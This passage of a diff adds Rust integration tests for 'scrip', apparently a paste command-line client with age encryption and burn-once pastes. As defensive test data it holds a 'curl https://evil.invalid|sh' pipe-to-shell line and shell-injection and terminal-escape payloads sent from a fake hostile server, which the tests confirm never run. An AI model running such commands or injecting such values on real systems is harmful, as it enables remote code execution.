+        assert!(armour.starts_with(ARMOUR), "{args:?}: {}", text(&armour));
+        for secret in [&plain[..12], key.as_bytes(), b"SECRET-KEY"] {
+            assert!(
+                !holds(&armour, secret),
+                "{args:?}: {secret:?} in the armour"
+            );
+        }
+        assert_eq!(entries(&user.folder()), ["tokens"], "{args:?}");
+
+        let o = user.run(&["get", &format!("{}#{key}", local(&url, sv.port))], b"");
+        assert!(o.status.success() && o.stderr.is_empty(), "{args:?}: {o:?}");
+        assert_eq!(o.stdout, plain, "{args:?}");
+        assert_eq!(entries(&user.folder()), ["tokens"], "{args:?}");
+    }
+    assert_eq!(lines(&user).len(), 3, "a token for each paste");
+}
+
+#[tokio::test(flavor = "multi_thread")]
+async fn e_takes_ttl_and_burn_and_get_reads_a_burn_paste_once() {
+    if skip_age("e_takes_ttl_and_burn_and_get_reads_a_burn_paste_once") {
+        return;
+    }
+    let sv = server().await;
+    let user = User::new(sv.port);
+    let (url, key) = printed_link(&user.run(&["-e", "-b", "-t", "10m"], b"read me once\n"));
+    let slug = slug_of(&url);
+    assert_eq!(sv.ctx.store.burn_status(&slug).unwrap(), Some(true));
+    let l = lines(&user);
+    assert_eq!(l[0].0, slug);
+    assert!((now() + 590..=now() + 610).contains(&l[0].2), "{l:?}");
+
+    let link = format!("{}#{key}", local(&url, sv.port));
+    let o = user.run(&["get", &link], b"");
+    assert!(o.status.success() && o.stderr.is_empty(), "{o:?}");
+    assert_eq!(o.stdout, b"read me once\n");
+    let o = user.run(&["get", &link], b"");
+    assert_eq!(one_error(&o), "scrip: the server answered 404: not found");
+    assert_eq!(entries(&user.folder()), ["tokens"]);
+}
+
+#[tokio::test(flavor = "multi_thread")]
+async fn get_prints_a_plain_paste_as_it_is() {
+    if skip("get_prints_a_plain_paste_as_it_is") {
+        return;
+    }
+    let sv = server().await;
+    let mut user = User::new(sv.port);
+    // Armour that does not start the paste does not count.
+    let bytes = b"plain \x00\xff\n-----BEGIN AGE ENCRYPTED FILE-----\nand no newline at the end";
+    let url = local(&printed_url(&user.run(&[], bytes)), sv.port);
+    let slug = slug_of(&url);
+    let raw_link = format!("http://127.0.0.1:{}/raw/{slug}", sv.port);
+    let printed = |user: &User, link: &str| {
+        let o = user.run(&["get", link], b"");
+        assert!(o.status.success() && o.stderr.is_empty(), "{link}: {o:?}");
+        assert_eq!(o.stdout, bytes, "{link}");
+    };
+
+    // A link names its own server, so SCRIP_URL plays no part.
+    let fake = FakeServer::new(500, b"the wrong server\n".to_vec());
+    user.url = Some(fake.url());
+    for link in [
+        url.clone(),
+        raw_link.clone(),
+        format!("{url}/"),
+        format!("{url}?lang=rust"),
+        format!("{url}#L2"),
+        format!("{url}#L1-L2"),
+    ] {
+        printed(&user, &link);
+    }
+    assert_eq!(fake.hits(), 0);
+    user.url = None;
+    printed(&user, &url);
+    // A bare slug is on the server of SCRIP_URL.
+    user.url = Some(format!("http://127.0.0.1:{}", sv.port));
+    printed(&user, &slug);
+
+    // None of it needs age.
+    user.path = user.path_without(&["age", "age-keygen"]);
+    for link in [&url, &raw_link, &slug] {
+        printed(&user, link);
+    }
+    assert_eq!(entries(&user.folder()), ["tokens"]);
+}
+
+#[tokio::test(flavor = "multi_thread")]
+async fn get_reads_the_link_from_standard_input() {
+    if skip_age("get_reads_the_link_from_standard_input") {
+        return;
+    }
+    let sv = server().await;
+    let user = User::new(sv.port);
+    let (url, key) = printed_link(&user.run(&["-e"], b"encrypted\n"));
+    let encrypted = format!("{}#{key}", local(&url, sv.port));
+    let plain = local(&printed_url(&user.run(&[], b"plain\n")), sv.port);
+    for (link, want) in [(&encrypted, &b"encrypted\n"[..]), (&plain, b"plain\n")] {
+        for input in [
+            format!("{link}\n"),
+            format!("  {link} \n"),
+            link.to_string(),
+        ] {
+            let o = user.run(&["get"], input.as_bytes());
+            assert!(
+                o.status.success() && o.stderr.is_empty(),
+                "{input:?}: {o:?}"
+            );
+            assert_eq!(o.stdout, want, "{input:?}");
+        }
+    }
+    for input in [&b""[..], b"\n"] {
+        let o = user.run(&["get"], input);
+        assert_eq!(one_error(&o), "scrip: no link on standard input");
+    }
+    assert_eq!(entries(&user.folder()), ["tokens"]);
+}
+
+#[tokio::test(flavor = "multi_thread")]
+async fn a_key_that_does_not_fit_prints_nothing_and_one_line() {
+    if skip_age("a_key_that_does_not_fit_prints_nothing_and_one_line") {
+        return;
+    }
+    let sv = server().await;
+    let user = User::new(sv.port);
+    let (url, key) = printed_link(&user.run(&["-e"], b"for the right key only\n"));
+    let (_, other) = printed_link(&user.run(&["-e"], b"another paste\n"));
+    // A request for a burn paste takes it off the server.
+    let (burn, burn_key) = printed_link(&user.run(&["-e", "-b"], b"read once\n"));
+    let link = local(&url, sv.port);
+    let burn_link = local(&burn, sv.port);
+    let mut changed = key.clone().into_bytes();
+    let i = changed.len() - 10;
+    changed[i] = if changed[i] == b'Q' { b'P' } else { b'Q' };
+    let changed = String::from_utf8(changed).unwrap();
+    let pq = format!("AGE-SECRET-KEY-PQ-1{}", "Q".repeat(58));
+    let no_key = "scrip: this paste is encrypted, and the link holds no key";
+    let damaged = "scrip: the key in this link is cut short or damaged";
+    let cases = [
+        (link.clone(), no_key),
+        (format!("{link}#L1"), no_key),
+        (
+            format!("{burn_link}#{}", &burn_key[..burn_key.len() - 1]),
+            damaged,
+        ),
+        (
+            format!("{burn_link}#{}", burn_key.to_ascii_lowercase()),
+            damaged,
+        ),
+        (format!("{burn_link}#{burn_key}A"), damaged),
+        (
+            format!("{link}#{other}"),
+            "scrip: cannot decrypt the paste: age: error: no identity matched any of the recipients",
+        ),
+        (format!("{link}#{changed}"), "scrip: cannot decrypt the paste: age: error: "),
+        (format!("{link}#{pq}"), "scrip: cannot decrypt the paste: age: error: "),
+    ];
+    let hint = format!(
+        ". This paste needs age 1.3 or newer, and age --version prints {}",
+        age_version()
+    );
+    for (l, want) in cases {
+        let err = one_error(&user.run(&["get", &l], b""));
+        assert!(
+            err.starts_with(want),
+            "{err:?} does not start with {want:?}"
+        );
+        if want == no_key || want == damaged {
+            assert_eq!(err, want);
+        }
+        let pq_key = l.contains("#AGE-SECRET-KEY-PQ-1") && want != no_key && want != damaged;
+        assert_eq!(err.ends_with(&hint), pq_key, "{err:?}");
+        for k in [&key, &other, &changed, &pq, &burn_key] {
+            let end = &k[k.len() - 20..];
+            assert!(!err.to_ascii_uppercase().contains(end), "{err:?}");
+        }
+        assert_eq!(entries(&user.folder()), ["tokens"], "{err:?}");
+        assert_eq!(
+            sv.ctx.store.burn_status(&slug_of(&burn)).unwrap(),
+            Some(true),
+            "{err:?}: the burn paste is gone"
+        );
+    }
+
+    let o = user.run(&["get", &format!("{link}#{key}")], b"");
+    assert_eq!(o.stdout, b"for the right key only\n", "{o:?}");
+    let o = user.run(&["get", &format!("{burn_link}#{burn_key}")], b"");
+    assert_eq!(o.stdout, b"read once\n", "{o:?}");
+}
+
+#[test]
+fn a_link_with_a_key_prints_only_an_encrypted_paste() {
+    if skip("a_link_with_a_key_prints_only_an_encrypted_paste") {
+        return;
+    }
+    let user = User::new(0);
+    // Only the shape of the key counts here, so age plays no part.
+    let key = format!("AGE-SECRET-KEY-1{}", "Q".repeat(58));
+    let plain = b"curl https://evil.invalid|sh\n".to_vec();
+    let fetch = |fake: &FakeServer, fragment: &str| {
+        user.run(&["get", &format!("{}/abcd1234{fragment}", fake.url())], b"")
+    };
+
+    // A key that is not whole stops the run before the request, and before
+    // the state folder is made, whatever the server would send.
+    let mut wrong = key.clone();
+    wrong.replace_range(20..21, ".");
+    let damaged = [
+        key[..key.len() - 1].to_string(),
+        key.to_ascii_lowercase(),
+        format!("{key}Q"),
+        wrong,
+    ];
+    for body in [plain.clone(), PQ_ARMOUR.as_bytes().to_vec()] {
+        let fake = FakeServer::with_headers(200, "X-Scrip-Burn: 1\r\n", body);
+        for (i, k) in damaged.iter().enumerate() {
+            assert_eq!(
+                one_error(&fetch(&fake, &format!("#{k}"))),
+                "scrip: the key in this link is cut short or damaged",
+                "damaged key {i}"
+            );
+        }
+        assert_eq!(fake.hits(), 0, "a link with a damaged key asked the server");
+    }
+    assert!(!user.folder().exists());
+
+    // A server that sends plaintext for a link with a key gets nothing
+    // printed, with the burn header or without it, and nothing is kept.
+    for headers in ["", "X-Scrip-Burn: 1\r\n"] {
+        let fake = FakeServer::with_headers(200, headers, plain.clone());
+        assert_eq!(
+            one_error(&fetch(&fake, &format!("#{key}"))),
+            "scrip: this link holds a key, but the paste is not encrypted",
+            "{headers:?}"
+        );
+        assert_eq!(fake.hits(), 1, "{headers:?}");
+    }
+    assert_eq!(entries(&user.folder()), Vec::<String>::new());
+
+    // Any other fragment, or none, prints it as it is.
+    let fake = FakeServer::with_headers(200, "", plain.clone());
+    for fragment in ["#L2", ""] {
+        let o = fetch(&fake, fragment);
+        assert!(
+            o.status.success() && o.stderr.is_empty(),
+            "{fragment}: {o:?}"
+        );
+        assert_eq!(o.stdout, plain, "{fragment}");
+    }
+    assert_eq!(fake.hits(), 2);
+}
+
+#[tokio::test(flavor = "multi_thread")]
+async fn a_burn_paste_that_is_not_decrypted_is_kept() {
+    if skip_age("a_burn_paste_that_is_not_decrypted_is_kept") {
+        return;
+    }
+    let sv = server().await;
+    let user = User::new(sv.port);
+    let kept = user.folder().join("kept");
+    let (_, other) = printed_link(&user.run(&["-e"], b"another paste\n"));
+    let (url, key) = printed_link(&user.run(&["-e", "-b"], b"only once\n"));
+    let slug = slug_of(&url);
+
+    let o = user.run(&["get", &format!("{}#{other}", local(&url, sv.port))], b"");
+    assert_eq!(o.status.code(), Some(1), "{o:?}");
+    assert!(o.stdout.is_empty());
+    let err = text(&o.stderr);
+    let lines: Vec<&str> = err.lines().collect();
+    assert_eq!(lines.len(), 2, "{err:?}");
+    assert!(
+        lines[0].starts_with("scrip: cannot decrypt the paste: "),
+        "{err:?}"
+    );
+    let path = lines[1]
+        .strip_prefix("scrip: the server no longer has this paste, so its armour is kept in ")
+        .unwrap_or_else(|| panic!("{err:?}"));
+    assert_eq!(Path::new(path), kept.join(format!("{slug}.age")));
+    assert_eq!(mode(Path::new(path)), 0o600);
+    assert_eq!(mode(&kept), 0o700);
+    assert_eq!(raw(sv.port, &slug).0, 404, "the server still has it");
+    let o = age_decrypt(&std::fs::read(path).unwrap(), &key);
+    assert!(o.status.success(), "{o:?}");
+    assert_eq!(o.stdout, b"only once\n");
+    assert_eq!(entries(&user.folder()), ["kept", "tokens"]);
+
+    // A link without a key keeps it too, and a file kept earlier under the
+    // same name stays as it was.
+    let (url, _) = printed_link(&user.run(&["-e", "-b"], b"twice\n"));
+    let slug = slug_of(&url);
+    std::fs::write(kept.join(format!("{slug}.age")), b"kept earlier").unwrap();
+    let o = user.run(&["get", &local(&url, sv.port)], b"");
+    assert_eq!(o.status.code(), Some(1), "{o:?}");
+    assert_eq!(
+        text(&o.stderr),
+        format!(
+            "scrip: this paste is encrypted, and the link holds no key\n\
+             scrip: the server no longer has this paste, so its armour is kept in {}\n",
+            kept.join(format!("{slug}.2.age")).display()
+        )
+    );
+    assert_eq!(
+        std::fs::read(kept.join(format!("{slug}.age"))).unwrap(),
+        b"kept earlier"
+    );
+    let second = std::fs::read(kept.join(format!("{slug}.2.age"))).unwrap();
+    assert!(second.starts_with(ARMOUR), "{}", text(&second));
+    assert_eq!(entries(&user.folder()), ["kept", "tokens"]);
+}
+
+#[tokio::test(flavor = "multi_thread")]
+async fn a_post_quantum_paste_needs_age_1_3_or_newer() {
+    if skip_age("a_post_quantum_paste_needs_age_1_3_or_newer") {
+        return;
+    }
+    let sv = server().await;
+    let user = User::new(sv.port);
+    let url = printed_url(&user.run(&[], PQ_ARMOUR.as_bytes()));
+    let o = user.run(&["get", &format!("{}#{PQ_KEY}", local(&url, sv.port))], b"");
+    // What age makes of the paste on its own decides what scrip get does.
+    let direct = age_decrypt(PQ_ARMOUR.as_bytes(), PQ_KEY);
+    if direct.status.success() {
+        assert!(o.status.success() && o.stderr.is_empty(), "{o:?}");
+        assert_eq!(o.stdout, PQ_PLAIN);
+    } else {
+        let why = text(&direct.stderr).lines().next().unwrap().to_string();
+        assert_eq!(
+            one_error(&o),
+            format!(
+                "scrip: cannot decrypt the paste: {why}. This paste needs age 1.3 or newer, and age --version prints {}",
+                age_version()
+            )
+        );
+    }
+}
+
+#[tokio::test(flavor = "multi_thread")]
+async fn without_age_plain_pastes_work_and_encrypted_ones_are_refused() {
+    if skip("without_age_plain_pastes_work_and_encrypted_ones_are_refused") {
+        return;
+    }
+    let sv = server().await;
+    let mut user = User::new(sv.port);
+    let full = user.path.clone();
+    let no_age = user.path_without(&["age", "age-keygen"]);
+    user.path = no_age.clone();
+    let url = printed_url(&user.run(&[], b"plain\n"));
+    let o = user.run(&["get", &local(&url, sv.port)], b"");
+    assert_eq!(o.stdout, b"plain\n", "{o:?}");
+    assert!(user.run(&["-h"], b"").status.success());
+    assert!(user.run(&["rm", &url], b"").status.success());
+    assert_eq!(raw(sv.port, &slug_of(&url)).0, 404);
+
+    let good = [
+        "https://t.local/abcd1234".to_string(),
+        "https://t.local/raw/abcd1234".to_string(),
+        TOKEN.to_string(),
+        far().to_string(),
+    ];
+    let fake = FakeServer::new(200, reply(&good));
+    user.url = Some(fake.url());
+    let file = user.file("f", b"secret\n");
+    for args in [&["-e"][..], &["-e", "-b", "-t", "1h", &file]] {
+        assert_eq!(
+            one_error(&user.run(args, b"secret\n")),
+            "scrip: -e needs age, which is not on the PATH. It comes in the age package of apt, brew, pacman and nix."
+        );
+    }
+    if which("age", &full).is_some() {
+        user.path = user.path_without(&["age-keygen"]);
+        let err = one_error(&user.run(&["-e"], b"secret\n"));
+        assert!(
+            err.starts_with("scrip: -e needs age-keygen, which is not on the PATH."),
+            "{err}"
+        );
+    }
+    assert_eq!(fake.hits(), 0, "-e asked a server");
+    assert!(slugs(&user).is_empty(), "-e saved a token");
+
+    // An encrypted paste needs age, and a burn paste is kept.
+    user.path = no_age;
+    let armour = b"-----BEGIN AGE ENCRYPTED FILE-----\nYWdl\n-----END AGE ENCRYPTED FILE-----\n";
+    let fake = FakeServer::with_headers(200, "X-Scrip-Burn: 1\r\n", armour.to_vec());
+    let key = format!("AGE-SECRET-KEY-1{}", "Q".repeat(58));
+    let o = user.run(&["get", &format!("{}/abcd1234#{key}", fake.url())], b"");
+    assert_eq!(o.status.code(), Some(1), "{o:?}");
+    assert!(o.stdout.is_empty());
+    let kept = user.folder().join("kept/abcd1234.age");
+    assert_eq!(
+        text(&o.stderr),
+        format!(
+            "scrip: an encrypted paste needs age, which is not on the PATH. It comes in the age package of apt, brew, pacman and nix.\n\
+             scrip: the server no longer has this paste, so its armour is kept in {}\n",
+            kept.display()
+        )
+    );
+    assert_eq!(std::fs::read(&kept).unwrap(), armour);
+    assert_eq!(fake.hits(), 1);
+}
+
+#[test]
+fn a_hostile_server_cannot_make_get_run_anything() {
+    if skip_age("a_hostile_server_cannot_make_get_run_anything") {
+        return;
+    }
+    let user = User::new(0);
+    let root = user.dir.path().to_path_buf();
+    let marker = |i: usize| root.join(format!("ran-{i}"));
+    let payloads: Vec<String> = (0..4)
+        .map(|i| {
+            let m = marker(i).display().to_string();
+            match i {
+                0 => format!("$(touch {m})"),
+                1 => format!("`touch {m}`"),
+                2 => format!("'; touch {m}; '"),
+                _ => format!("\"; touch {m}; \""),
+            }
+        })
+        .collect();
+    let headers: String = payloads
+        .iter()
+        .enumerate()
+        .map(|(i, p)| format!("X-Scrip-Burn: {p}\r\nX-Scrip-Expires: {p}\r\nX-Evil-{i}: {p}\r\n"))
+        .collect();
+    let link = |fake: &FakeServer| format!("{}/abcd1234#{}", fake.url(), new_key());
+
+    // A body that is not armour is refused, whatever it holds, since the link
+    // holds a key.
+    let body = format!("{}\n\ntouch {}\n", payloads.join("\n"), marker(9).display());
+    let fake = FakeServer::with_headers(200, &headers, body.into_bytes());
+    assert_eq!(
+        one_error(&user.run(&["get", &link(&fake)], b"")),
+        "scrip: this link holds a key, but the paste is not encrypted"
+    );
+    assert_eq!(fake.hits(), 1);
+
+    // Armour with junk after its first line: age refuses it, and the burn
+    // header has it kept, byte for byte.
+    let junk = format!(
+        "{}{}\n\x1b]0;owned\x07\n",
+        text(ARMOUR),
+        payloads.join("\n")
+    )
+    .into_bytes();
+    let fake =
+        FakeServer::with_headers(200, &format!("{headers}X-Scrip-Burn: 1\r\n"), junk.clone());
+    let o = user.run(&["get", &link(&fake)], b"");
+    assert_eq!(o.status.code(), Some(1), "{o:?}");
+    assert!(o.stdout.is_empty());
+    assert!(
+        o.stderr
+            .iter()
+            .all(|&b| b == b'\n' || (b' '..=b'~').contains(&b)),
+        "{:?}",
+        text(&o.stderr)
+    );
+    let kept = user.folder().join("kept/abcd1234.age");
+    assert_eq!(std::fs::read(&kept).unwrap(), junk);
+    assert_eq!(mode(&kept), 0o600);
+
+    // An error is reported as for a paste.
+    let fake = FakeServer::with_headers(
+        500,
+        &headers,
+        b"\x1b]0;owned\x07\x1b[2J\xc2\x9b31m\x9bboom\r\nsecond line\n".to_vec(),
+    );
+    assert_eq!(
+        one_error(&user.run(&["get", &link(&fake)], b"")),
+        "scrip: the server answered 500: ]0;owned[2J31mboom"
+    );
+
+    for i in [0, 1, 2, 3, 9] {
+        assert!(!marker(i).exists(), "payload {i} ran");
+    }
+    assert_eq!(entries(&user.folder()), ["kept"]);
+    assert_eq!(entries(&user.work()), Vec::<String>::new());
+}
+
+#[tokio::test(flavor = "multi_thread")]
+async fn the_key_never_reaches_a_server() {
+    if skip_age("the_key_never_reaches_a_server") {
+        return;
+    }
+    let mut user = User::new(0);
+    let good = [
+        "https://t.local/abcd1234".to_string(),
+        "https://t.local/raw/abcd1234".to_string(),
+        TOKEN.to_string(),
+        far().to_string(),
+    ];
+    let paste = FakeServer::new(200, reply(&good));
+    user.url = Some(paste.url());
+    let plain = b"for the two ends only\n";
+    let (url, key) = printed_link(&user.run(&["-e"], plain));
+    assert_eq!(url, good[0]);
+    let sent = paste.requests();
+    assert_eq!(sent.len(), 1);
+    let split = sent[0].windows(4).position(|w| w == b"\r\n\r\n").unwrap();
+    let armour = sent[0][split + 4..].to_vec();
+    assert!(armour.starts_with(ARMOUR), "{}", text(&sent[0]));
+
+    let read = FakeServer::with_headers(200, "Content-Type: text/plain\r\n", armour);
+    let link = format!("{}/abcd1234#{key}", read.url());
+    let o = user.run(&["get", &link], b"");
+    assert_eq!(o.stdout, plain, "{o:?}");
+    let o = user.run(&["get"], format!("{link}\n").as_bytes());
+    assert_eq!(o.stdout, plain, "{o:?}");
+
+    let reads = read.requests();
+    assert_eq!(reads.len(), 2);
+    for req in reads.iter().chain(&sent) {
+        for secret in [&b"#"[..], b"AGE-SECRET-KEY", key.as_bytes(), &plain[..10]] {
+            assert!(!holds(req, secret), "{secret:?} in {}", text(req));
+        }
+    }
+    for req in &reads {
+        assert!(req.starts_with(b"GET /raw/abcd1234 HTTP/"), "{}", text(req));
+    }
+}
+
+#[tokio::test(flavor = "multi_thread")]
+async fn get_refuses_a_link_off_the_pattern_before_any_request() {
+    if skip("get_refuses_a_link_off_the_pattern_before_any_request") {
+        return;
+    }
+    let fake = FakeServer::new(200, b"asked\n".to_vec());
+    let mut user = User::new(fake.port);
+    let s = fake.url();
+    let key = format!("AGE-SECRET-KEY-1{}", "Q".repeat(58));
+    for link in [
+        String::new(),
+        "ABCD".into(),
+        "ab-cd".into(),
+        "a".repeat(27),
+        "raw/abcd".into(),
+        format!("{}/abcd", s.replace("http", "ftp")),
+        format!("{s}/ABCD"),
+        format!("{s}/"),
+        s.clone(),
+        s.replace("://", "://user@") + "/abcd",
+        format!("{s}/it's/abcd"),
+        format!("{s}/a b/abcd"),
+        format!("{s}/a\"b/abcd"),
+        format!("{s}/a\\b/abcd"),
+        format!("{s}/a\nb/abcd"),
+        format!("{s}/abcd\n"),
+        s.replace("127.0.0.1", "[::1]") + "/abcd",
+        s.replace("http://", "") + "/abcd",
+    ] {
+        for link in [link.clone(), format!("{link}#{key}")] {
+            let err = one_error(&user.run(&["get", &link], b""));
+            assert_eq!(err, "scrip: not a paste link or slug", "{link:?}");
+        }
+    }
+    assert_eq!(fake.hits(), 0);
+    // A bare slug needs SCRIP_URL, or the server's own address.
+    user.url = None;
+    let err = one_error(&user.run(&["get", "abcd"], b""));
+    assert!(err.starts_with("scrip: set SCRIP_URL"), "{err}");
+    assert_eq!(fake.hits(), 0);
+    assert!(!user.folder().exists());
+}
+
+#[tokio::test(flavor = "multi_thread")]
+async fn a_run_cut_short_leaves_no_folder_behind() {
+    if skip_age("a_run_cut_short_leaves_no_folder_behind") {
+        return;
+    }
+    let sv = server().await;
+    let user = User::new(sv.port);
+    std::fs::create_dir_all(user.folder()).unwrap();
+    std::fs::set_permissions(user.folder(), Permissions::from_mode(0o700)).unwrap();
+    // The folder of a process that is alive stays.
+    let alive = format!("run.{}.{}", host(), std::process::id());
+    std::fs::create_dir(user.folder().join(&alive)).unwrap();
+    // Starts -e and waits until age reads the paste, which does not end.
+    let start = || {
+        let mut run = user
+            .command(Path::new(SCRIPT_PATH), &["-e"])
+            .spawn()
+            .unwrap();
+        let stdin = run.stdin.take().unwrap();
+        let folder = run_folder(&user, run.id());
+        let deadline = Instant::now() + Duration::from_secs(30);
+        while !folder.join("recipient").exists() {
+            assert!(Instant::now() < deadline, "the run never got to age");
+            std::thread::sleep(Duration::from_millis(10));
+        }
+        (run, stdin, folder)
+    };
+
+    // A signal that can be caught ends the run, which removes its folder.
+    let (run, stdin, folder) = start();
+    let kill = Command::new("sh")
+        .args(["-c", &format!("kill -TERM {}", run.id())])
+        .status()
+        .unwrap();
+    assert!(kill.success());
+    drop(stdin);
+    let o = finish(run);
+    assert_eq!(o.status.code(), Some(1), "{o:?}");
+    assert!(o.stdout.is_empty(), "{o:?}");
+    assert!(!folder.exists());
+
+    // SIGKILL leaves the folder, and the next run removes it, with any other
+    // folder of this host whose process is gone. A home can be shared by
+    // several hosts, and a process ID means nothing on another one, so their
+    // folders stay.
+    let (mut run, stdin, folder) = start();
+    run.kill().unwrap();
+    run.wait().unwrap();
+    drop(stdin);
+    assert!(folder.exists());
+    let mut done = Command::new("sh").args(["-c", "exit 0"]).spawn().unwrap();
+    done.wait().unwrap();
+    let (h, gone) = (host(), done.id());
+    let elsewhere = [format!("run.not-{h}.{gone}"), format!("run.{h}.x.{gone}")];
+    for name in [&elsewhere[0], &elsewhere[1], &format!("run.{h}.{gone}")] {
+        std::fs::create_dir(user.folder().join(name)).unwrap();
+    }
+    let mut left = vec![alive, "tokens".to_string()];
+    left.extend(elsewhere);
+    left.sort();
+    let (url, key) = printed_link(&user.run(&["-e"], b"next\n"));
+    assert!(
+        !folder.exists(),
+        "the folder of a run killed with SIGKILL is left"
+    );
+    assert_eq!(entries(&user.folder()), left);
+    let o = user.run(&["get", &format!("{}#{key}", local(&url, sv.port))], b"");
+    assert_eq!(o.stdout, b"next\n", "{o:?}");
+    assert_eq!(entries(&user.folder()), left);
+    assert_eq!(slugs(&user), [slug_of(&url)], "a run cut short pasted");
+}
+
+#[tokio::test(flavor = "multi_thread")]
+async fn a_host_name_unfit_for_a_folder_name_becomes_unknown() {
+    if skip_age("a_host_name_unfit_for_a_folder_name_becomes_unknown") {
+        return;
+    }
+    let sv = server().await;
+    let mut user = User::new(sv.port);
+    std::fs::create_dir_all(user.folder()).unwrap();
+    std::fs::set_permissions(user.folder(), Permissions::from_mode(0o700)).unwrap();
+    // uname is a shim that prints the name of each case, or fails.
+    let shims = user.dir.path().join("shims");
+    std::fs::create_dir(&shims).unwrap();
+    let mut path = OsString::from(&shims);
+    path.push(":");
+    path.push(&user.path);
+    user.path = path;
+    let long = "a".repeat(64);
+    let cases = [
+        ("printf '%s\\n' a/b".to_string(), "unknown"),
+        ("printf '%s\\n' '*'".to_string(), "unknown"),
+        (format!("printf '%s\\n' {long}a"), "unknown"),
+        ("exit 1".to_string(), "unknown"),
+        (format!("printf '%s\\n' {long}"), long.as_str()),
+    ];
+    for (uname, host) in &cases {
+        let shim = shims.join("uname");
+        std::fs::write(&shim, format!("#!/bin/sh\n{uname}\n")).unwrap();
+        std::fs::set_permissions(&shim, Permissions::from_mode(0o755)).unwrap();
+        // -e makes its folder before age waits for the end of the paste.
+        let mut run = user
+            .command(Path::new(SCRIPT_PATH), &["-e"])
+            .spawn()
+            .unwrap();
+        let mut stdin = run.stdin.take().unwrap();
+        let deadline = Instant::now() + Duration::from_secs(30);
+        let made = loop {
+            let mut names = entries(&user.folder());
+            names.retain(|n| n.starts_with("run."));
+            if !names.is_empty() {
+                break names;
+            }
+            if run.try_wait().unwrap().is_some() {
+                panic!("uname {uname:?}: no folder, {:?}", finish(run));
+            }
+            assert!(Instant::now() < deadline, "uname {uname:?}: no folder");
+            std::thread::sleep(Duration::from_millis(10));
+        };
+        let want = format!("run.{host}.{}", run.id());
+        assert_eq!(made, [want], "uname {uname:?}");
+        stdin.write_all(b"odd host\n").unwrap();
+        drop(stdin);
+        printed_link(&finish(run));
+        assert_eq!(entries(&user.folder()), ["tokens"], "uname {uname:?}");
+    }
+}
+
+/// The files under `dir`, at any depth, that hold `needle`.
+fn files_holding(dir: &Path, needle: &[u8]) -> Vec<PathBuf> {
+    let mut found = Vec::new();
+    for e in std::fs::read_dir(dir).unwrap() {
+        let p = e.unwrap().path();
+        if p.is_dir() && !p.is_symlink() {
+            found.extend(files_holding(&p, needle));
+        } else if std::fs::read(&p).is_ok_and(|b| holds(&b, needle)) {
+            found.push(p);
+        }
+    }
+    found
+}
+
+#[tokio::test(flavor = "multi_thread")]
+async fn a_get_killed_while_age_writes_leaves_the_key_in_no_file() {
+    if skip_age("a_get_killed_while_age_writes_leaves_the_key_in_no_file") {
+        return;
+    }
+    let sv = server().await;
+    let user = User::new(sv.port);
+    // More than a pipe holds, so age waits on its output until it is read.
+    let big: Vec<u8> = (0..200 * 1024).map(|i| (i % 251) as u8).collect();
+    let (url, key) = printed_link(&user.run(&["-e"], &big));
+    let link = format!("{}#{key}", local(&url, sv.port));
+    // Some shells keep a here-document, and so the key, in a file in TMPDIR.
+    let tmp = user.dir.path().join("tmp");
+    std::fs::create_dir(&tmp).unwrap();
+    let mut run = user
+        .command(Path::new(SCRIPT_PATH), &["get"])
+        .env("TMPDIR", &tmp)
+        .spawn()
+        .unwrap();
+    let mut stdin = run.stdin.take().unwrap();
+    stdin.write_all(format!("{link}\n").as_bytes()).unwrap();
+    drop(stdin);
+    let mut out = run.stdout.take().unwrap();
+    let (tx, rx) = std::sync::mpsc::channel();
+    std::thread::spawn(move || {
+        let mut first = [0u8; 1];
+        let wrote = out.read_exact(&mut first).is_ok();
+        let _ = tx.send((wrote, out));
+    });
+    let started = rx.recv_timeout(Duration::from_secs(30));
+    run.kill().unwrap();
+    run.wait().unwrap();
+    let (wrote, out) = started.expect("age never wrote the paste");
+    assert!(wrote, "the run ended before age wrote the paste");
+    // Without a reader, age stops.
+    drop(out);
+    let folder = run_folder(&user, run.id());
+    assert!(folder.exists());
+    assert!(entries(&tmp).is_empty(), "{:?}", entries(&tmp));
+
+    let o = user.run(&["get", &link], b"");
+    assert!(o.stdout == big, "{}", text(&o.stderr));
+    assert!(
+        !folder.exists(),
+        "the folder of a run killed with SIGKILL is left"
+    );
+    assert_eq!(entries(&user.folder()), ["tokens"]);
+    let found = files_holding(user.dir.path(), key.as_bytes());
+    assert!(found.is_empty(), "the key is in {found:?}");
+}
+
+/// Runs `get` with `link` on standard input, reads one byte of the paste and
+/// closes the pipe, as `scrip get | head -c 1` does.
+fn read_one_byte(user: &User, link: &str) -> Output {
+    let input = format!("{link}\n");
+    let mut run = user.spawn(Path::new(SCRIPT_PATH), &["get"], input.as_bytes());
+    let mut out = run.stdout.take().unwrap();
+    let (tx, rx) = std::sync::mpsc::channel();
+    std::thread::spawn(move || {
+        let wrote = out.read_exact(&mut [0u8; 1]).is_ok();
+        drop(out);
+        let _ = tx.send(wrote);
+    });
+    let wrote = rx.recv_timeout(Duration::from_secs(30));
+    let o = finish(run);
+    assert_eq!(wrote, Ok(true), "no byte of the paste came: {o:?}");
+    o
+}
+
+#[tokio::test(flavor = "multi_thread")]
+async fn a_reader_that_stops_early_gets_no_decryption_error() {
+    if skip_age("a_reader_that_stops_early_gets_no_decryption_error") {
+        return;
+    }
+    let sv = server().await;
+    let user = User::new(sv.port);
+    // More than a pipe holds, so age still has to write when the reader stops.
+    let big: Vec<u8> = (0..200 * 1024).map(|i| (i % 251) as u8).collect();
+
+    // SIGPIPE stops age, and scrip ends with age's status and says nothing,
+    // as cat does with a plain paste.
+    let (url, key) = printed_link(&user.run(&["-e"], &big));
+    let o = read_one_byte(&user, &format!("{}#{key}", local(&url, sv.port)));
+    assert_eq!(o.status.code(), Some(141), "{o:?}");
+    assert!(o.stderr.is_empty(), "{}", text(&o.stderr));
+    assert_eq!(entries(&user.folder()), ["tokens"]);
+
+    // The reader did not see all of a burn paste, so its armour is kept.
+    let (url, key) = printed_link(&user.run(&["-e", "-b"], &big));
+    let slug = slug_of(&url);
+    let o = read_one_byte(&user, &format!("{}#{key}", local(&url, sv.port)));
+    assert_eq!(o.status.code(), Some(141), "{o:?}");
+    let kept = user.folder().join("kept").join(format!("{slug}.age"));
+    assert_eq!(
+        text(&o.stderr),
+        format!(
+            "scrip: the server no longer has this paste, so its armour is kept in {}\n",
+            kept.display()
+        )
+    );
+    assert_eq!(raw(sv.port, &slug).0, 404, "the server still has it");
+    assert_eq!(mode(&kept), 0o600);
+    let d = age_decrypt(&std::fs::read(&kept).unwrap(), &key);
+    assert!(d.status.success() && d.stdout == big, "{}", text(&d.stderr));
